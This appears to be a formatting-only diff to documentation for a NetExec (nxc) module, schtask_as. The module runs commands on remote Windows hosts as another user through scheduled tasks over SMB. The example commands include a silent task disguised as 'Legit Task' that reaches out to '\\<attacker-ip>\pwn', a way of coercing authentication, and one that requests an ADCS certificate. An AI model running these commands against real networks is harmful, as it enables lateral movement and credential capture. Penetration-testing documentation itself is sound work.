@@ -24,21 +24,21 @@
 
     ```text
     CMD            Command to execute
-USER           User to execute command as
-BINARY         OPTIONAL: Upload the binary to be executed by CMD
-TASK           OPTIONAL: Set a name for the scheduled task name
-FILE           OPTIONAL: Set a name for the command output file
-LOCATION       OPTIONAL: Set a location for the command output file (e.g. 'C:\\Windows\\Temp\\')
-SILENTCOMMAND  OPTIONAL: Do not retrieve output
-CA             OPTIONAL: Set the Certificate Authority name to ask the certificate from (i.e: SERVER\\CA_NAME)
-TEMPLATE       OPTIONAL: Set the name of the template to request a certificate from
+    USER           User to execute command as
+    BINARY         OPTIONAL: Upload the binary to be executed by CMD
+    TASK           OPTIONAL: Set a name for the scheduled task name
+    FILE           OPTIONAL: Set a name for the command output file
+    LOCATION       OPTIONAL: Set a location for the command output file (e.g. 'C:\\Windows\\Temp\\')
+    SILENTCOMMAND  OPTIONAL: Do not retrieve output
+    CA             OPTIONAL: Set the Certificate Authority name to ask the certificate from (i.e: SERVER\\CA_NAME)
+    TEMPLATE       OPTIONAL: Set the name of the template to request a certificate from
 
-Example:
--------
-nxc smb <ip> -u <user> -p <password> -M schtask_as -o USER=Administrator CMD=whoami
-nxc smb <ip> -u <user> -p <password> -M schtask_as -o USER=Administrator CMD='bin.exe --option' BINARY=bin.exe
-nxc smb <ip> -u <user> -p <password> -M schtask_as -o USER=Administrator CMD='dir \\<attacker-ip>\pwn' TASK='Legit Task' SILENTCOMMAND='True'
-nxc smb <ip> -u <user> -p <password> -M schtask_as -o USER=Administrator CMD=certreq CA='ADCS\whiteflag-ADCS-CA' TEMPLATE=User
+    Example:
+    -------
+    nxc smb <ip> -u <user> -p <password> -M schtask_as -o USER=Administrator CMD=whoami
+    nxc smb <ip> -u <user> -p <password> -M schtask_as -o USER=Administrator CMD='bin.exe --option' BINARY=bin.exe
+    nxc smb <ip> -u <user> -p <password> -M schtask_as -o USER=Administrator CMD='dir \\<attacker-ip>\pwn' TASK='Legit Task' SILENTCOMMAND='True'
+    nxc smb <ip> -u <user> -p <password> -M schtask_as -o USER=Administrator CMD=certreq CA='ADCS\whiteflag-ADCS-CA' TEMPLATE=User
     ```
 
 ## Usage
